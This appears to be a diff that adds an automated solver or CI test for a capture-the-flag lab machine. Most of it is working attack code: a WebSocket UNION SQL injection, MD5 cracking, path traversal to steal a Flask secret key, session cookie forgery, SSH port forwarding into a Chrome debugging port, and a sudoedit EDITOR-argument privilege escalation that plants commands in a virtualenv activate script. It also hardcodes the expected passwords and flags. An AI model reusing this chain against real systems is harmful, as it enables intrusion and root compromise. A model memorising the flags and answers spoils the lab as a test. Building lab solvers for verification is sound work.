@@ -1,0 +1,317 @@
+from __future__ import annotations
+
+import argparse
+import hashlib
+import json
+import re
+import select
+import socket
+import socketserver
+import threading
+import time
+from pathlib import Path
+
+import paramiko
+import requests
+import websocket
+from flask import Flask
+
+
+WEB_FLAG_RE = re.compile(r"TTP\{[a-z0-9]{16}\}")
+
+
+def free_port() -> int:
+    with socket.socket() as sock:
+        sock.bind(("127.0.0.1", 0))
+        return sock.getsockname()[1]
+
+
+def ws_request(target: str, port: int, version: str) -> dict:
+    connection = websocket.create_connection(
+        f"ws://{target}:{port}/version",
+        timeout=10,
+        host="qreader.ttp",
+        origin="http://qreader.ttp",
+    )
+    try:
+        connection.send(json.dumps({"version": version}))
+        return json.loads(connection.recv())
+    finally:
+        connection.close()
+
+
+def ssh_client(target: str, port: int, username: str, password: str) -> paramiko.SSHClient:
+    client = paramiko.SSHClient()
+    client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+    client.connect(
+        target,
+        port=port,
+        username=username,
+        password=password,
+        timeout=12,
+        banner_timeout=12,
+        auth_timeout=12,
+    )
+    return client
+
+
+
+
+def start_ssh_forward(transport: paramiko.Transport, local_port: int, remote_host: str, remote_port: int):
+    class ForwardHandler(socketserver.BaseRequestHandler):
+        def handle(self):
+            channel = transport.open_channel(
+                "direct-tcpip",
+                (remote_host, remote_port),
+                self.request.getpeername(),
+            )
+            if channel is None:
+                return
+            try:
+                while True:
+                    readable, _, _ = select.select([self.request, channel], [], [], 30)
+                    if not readable:
+                        continue
+                    if self.request in readable:
+                        data = self.request.recv(65536)
+                        if not data:
+                            break
+                        channel.sendall(data)
+                    if channel in readable:
+                        data = channel.recv(65536)
+                        if not data:
+                            break
+                        self.request.sendall(data)
+            finally:
+                channel.close()
+
+    class ForwardServer(socketserver.ThreadingTCPServer):
+        allow_reuse_address = True
+        daemon_threads = True
+
+    server = ForwardServer(("127.0.0.1", local_port), ForwardHandler)
+    thread = threading.Thread(target=server.serve_forever, daemon=True)
+    thread.start()
+    return server, thread
+
+def run(client: paramiko.SSHClient, command: str, timeout: int = 25) -> str:
+    _, stdout, stderr = client.exec_command(command, timeout=timeout, get_pty=True)
+    output = stdout.read().decode("utf-8", errors="replace")
+    error = stderr.read().decode("utf-8", errors="replace")
+    status = stdout.channel.recv_exit_status()
+    if status != 0:
+        raise AssertionError(f"Remote command failed ({status}): {command}\n{output}\n{error}")
+    return output
+
+
+def sign_flask_session(secret: str, user_id: str) -> str:
+    app = Flask("socket-agile-e2e")
+    app.secret_key = secret
+    serializer = app.session_interface.get_signing_serializer(app)
+    if serializer is None:
+        raise AssertionError("Flask did not provide a session serializer")
+    return serializer.dumps({"_fresh": True, "_user_id": str(user_id)})
+
+
+def main():
+    parser = argparse.ArgumentParser()
+    parser.add_argument("--target", default="127.0.0.1")
+    parser.add_argument("--http-port", type=int, default=8080)
+    parser.add_argument("--ws-port", type=int, default=25789)
+    parser.add_argument("--ssh-port", type=int, default=22022)
+    args = parser.parse_args()
+
+    http_root = f"http://{args.target}:{args.http_port}"
+    qreader_headers = {"Host": "qreader.ttp"}
+    superpass_headers = {"Host": "superpass.ttp"}
+
+    # Stage 1: QReader's browser-facing WebSocket version check.
+    response = ws_request(
+        args.target,
+        args.ws_port,
+        '0.0.3" UNION SELECT id, site, password_hash, username FROM passwords WHERE username=\'qa\'-- ',
+    )
+    message = response.get("message", {})
+    assert isinstance(message, dict), response
+    password_hash = message.get("released_date", "")
+    assert re.fullmatch(r"[0-9a-f]{32}", password_hash), response
+
+    # Recover the QA password from the published wordlist using the leaked raw-MD5 hash.
+    # CI uses hashlib because Ubuntu's stock John package is not the Jumbo build used by player AttackBoxes.
+    wordlist = Path(__file__).with_name("wordlist.txt")
+    qa_password = next(
+        (
+            candidate
+            for candidate in wordlist.read_text(encoding="utf-8").splitlines()
+            if hashlib.md5(candidate.encode("utf-8"), usedforsecurity=False).hexdigest() == password_hash
+        ),
+        None,
+    )
+    assert qa_password == "denjanjade122566", "The leaked QA MD5 hash was not recoverable from the supplied wordlist"
+
+    # Stage 2: Reuse the recovered account on the separate Superpass website.
+    session = requests.Session()
+    login = session.post(
+        http_root + "/account/login",
+        headers=superpass_headers,
+        data={"username": "qa", "password": qa_password},
+        allow_redirects=True,
+        timeout=12,
+    )
+    assert login.status_code == 200 and "Welcome to your vault" in login.text, login.text
+
+    lfi = session.get(
+        http_root + "/download",
+        headers=superpass_headers,
+        params={"fn": "../../app/app/superpass/app.py"},
+        timeout=12,
+    )
+    assert lfi.status_code == 200 and "SECRET_KEY" in lfi.text, lfi.text
+    secret_match = re.search(r'SECRET_KEY\s*=\s*"([^"]+)"', lfi.text)
+    assert secret_match, "Superpass application source did not disclose its configured session key"
+    secret = secret_match.group(1)
+
+    forged_cookie = sign_flask_session(secret, "2")
+    forged = requests.Session()
+    forged.cookies.set("session", forged_cookie)
+    vault = forged.get(http_root + "/vault", headers=superpass_headers, timeout=12)
+    assert vault.status_code == 200 and "Agile SSH" in vault.text, vault.text
+
+    corum_match = re.search(
+        r"<strong>Agile SSH</strong>.*?<span class=\"password-value\" data-password=\"([^\"]+)\"",
+        vault.text,
+        re.DOTALL,
+    )
+    assert corum_match, "The forged Superpass session did not expose the expected SSH vault entry"
+    corum_password = corum_match.group(1)
+    web_flag = WEB_FLAG_RE.search(vault.text)
+    assert web_flag and web_flag.group(0) == "TTP{q7m2v5k4r3x6p2wy}", "Superpass vault did not expose the expected Web Flag"
+
+    corum = ssh_client(args.target, args.ssh_port, "corum", corum_password)
+    try:
+        user_output = run(corum, "id -un && cat /home/corum/user.txt")
+        assert "corum" in user_output and "TTP{m4r2k6v3q7x5p2wz}" in user_output
+
+        # Stage 3: Reach the internal test browser through the SSH-only debug port.
+        local_port = free_port()
+        transport = corum.get_transport()
+        assert transport is not None and transport.is_active(), "The corum SSH transport is not active"
+        forward_server, forward_thread = start_ssh_forward(
+            transport,
+            local_port,
+            "127.0.0.1",
+            41829,
+        )
+        try:
+            targets = None
+            for _ in range(90):
+                try:
+                    targets = requests.get(
+                        f"http://127.0.0.1:{local_port}/json",
+                        timeout=2,
+                    ).json()
+                    if targets:
+                        break
+                except Exception:
+                    time.sleep(1)
+            assert targets, "Chrome remote debugging endpoint did not become available"
+            target_page = next(
+                (item for item in targets if "test.superpass.ttp" in item.get("url", "")),
+                None,
+            )
+            assert target_page, targets
+            debug_url = target_page["webSocketDebuggerUrl"]
+            debug_url = debug_url.replace("localhost:41829", f"127.0.0.1:{local_port}")
+            debug_url = debug_url.replace("127.0.0.1:41829", f"127.0.0.1:{local_port}")
+
+            debug = websocket.create_connection(
+                debug_url,
+                timeout=10,
+                origin=f"http://127.0.0.1:{local_port}",
+            )
+            try:
+                debug.send(
+                    json.dumps(
+                        {
+                            "id": 1,
+                            "method": "Runtime.evaluate",
+                            "params": {
+                                "expression": "document.querySelector('.password-value').textContent",
+                                "returnByValue": True,
+                            },
+                        }
+                    )
+                )
+                result = None
+                for _ in range(10):
+                    packet = json.loads(debug.recv())
+                    if packet.get("id") == 1:
+                        result = packet["result"]["result"].get("value")
+                        break
+                assert result, "The internal QA browser did not reveal its vault value"
+                edwards_password = result.strip()
+            finally:
+                debug.close()
+        finally:
+            forward_server.shutdown()
+            forward_server.server_close()
+            forward_thread.join(timeout=5)
+    finally:
+        corum.close()
+
+    edwards = ssh_client(args.target, args.ssh_port, "edwards", edwards_password)
+    try:
+        sudo_version = run(edwards, "sudo -V | head -n 1")
+        assert "1.9.9" in sudo_version, sudo_version
+        policy = run(edwards, "sudo -l")
+        assert "/app/config_test.json" in policy and "sudoedit" in policy, policy
+
+        editor_script = r'''#!/usr/bin/python3
+import sys
+for candidate in sys.argv[1:]:
+    try:
+        data = open(candidate, "r", encoding="utf-8").read()
+        if "VIRTUAL_ENV" in data and "deactivate" in data:
+            with open(candidate, "a", encoding="utf-8") as handle:
+                handle.write("\n/bin/cp /root/root.txt /tmp/socket-agile-root.txt\n/bin/chmod 0644 /tmp/socket-agile-root.txt\n")
+    except (OSError, UnicodeDecodeError):
+        pass
+'''
+        sftp = edwards.open_sftp()
+        with sftp.file("/tmp/socket-agile-editor.py", "w") as handle:
+            handle.write(editor_script)
+        sftp.chmod("/tmp/socket-agile-editor.py", 0o755)
+        sftp.close()
+
+        run(
+            edwards,
+            'EDITOR="/tmp/socket-agile-editor.py -- /app/venv/bin/activate" '
+            "sudo -u dev_admin sudoedit /app/config_test.json",
+            timeout=30,
+        )
+
+        root_output = ""
+        for _ in range(150):
+            try:
+                root_output = run(
+                    edwards,
+                    "/bin/cat /tmp/socket-agile-root.txt",
+                    timeout=6,
+                )
+                if "TTP{z5p3w7k2m6q4r2vx}" in root_output:
+                    break
+            except Exception:
+                pass
+            time.sleep(1)
+        assert "TTP{z5p3w7k2m6q4r2vx}" in root_output, root_output
+    finally:
+        edwards.close()
+
+    print(
+        "PASS: QReader WebSocket SQLi -> QA credential reuse -> Superpass LFI/session "
+        "-> Web Flag/SSH corum -> internal Chrome Debug -> SSH edwards -> sudoedit CVE -> Root."
+    )
+
+
+if __name__ == "__main__":
+    main()
